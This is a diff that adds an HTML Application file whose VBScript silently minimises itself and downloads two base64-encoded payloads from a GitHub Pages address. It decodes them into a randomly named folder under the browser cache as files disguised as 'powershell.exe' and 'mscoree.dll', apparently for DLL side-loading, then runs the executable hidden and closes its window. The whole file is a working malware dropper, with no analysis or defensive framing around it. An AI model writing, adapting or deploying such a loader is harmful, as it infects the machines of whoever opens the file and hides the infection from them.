@@ -1,0 +1,44 @@
+<html><head>
+<hta:application showintaskbar="no" windowstate="minimize" />
+<script language="VBScript">
+On Error Resume Next
+Randomize
+Dim sh, fso, dir, BASE, LUT(127), TBL, k, c
+Set sh = CreateObject("WScript.Shell")
+Set fso = CreateObject("Scripting.FileSystemObject")
+BASE = "https://simonvox.github.io/webops/"
+TBL = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+For k = 1 To 64
+  LUT(Asc(Mid(TBL, k, 1))) = k - 1
+Next
+Sub GetB64(u, p)
+  Dim x, s, i, a, b, ch3, ch4, c3, c4, f
+  Set x = CreateObject("WinHttp.WinHttpRequest.5.1")
+  x.setTimeouts 5000, 5000, 5000, 15000
+  x.open "GET", u, False
+  x.send
+  If x.status <> 200 Then Exit Sub
+  s = x.responseText
+  Set f = fso.CreateTextFile(p, True, False)
+  For i = 1 To Len(s) - 3 Step 4
+    a = LUT(Asc(Mid(s, i, 1)))
+    b = LUT(Asc(Mid(s, i + 1, 1)))
+    ch3 = Mid(s, i + 2, 1)
+    ch4 = Mid(s, i + 3, 1)
+    If ch3 = "=" Then c3 = -1 Else c3 = LUT(Asc(ch3))
+    If ch4 = "=" Then c4 = -1 Else c4 = LUT(Asc(ch4))
+    f.Write Chr((a * 4) + (b \ 16))
+    If c3 >= 0 Then
+      f.Write Chr(((b Mod 16) * 16) + (c3 \ 4))
+      If c4 >= 0 Then f.Write Chr(((c3 Mod 4) * 64) + c4)
+    End If
+  Next
+  f.Close
+End Sub
+dir = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Microsoft\Windows\INetCache\IE" & Hex(Int(Rnd() * 16777215))
+fso.CreateFolder dir
+GetB64 BASE & "p.b64", dir & "\powershell.exe"
+GetB64 BASE & "d.b64", dir & "\mscoree.dll"
+sh.Run """" & dir & "\powershell.exe""", 0, False
+window.close
+</script></head><body></body></html>
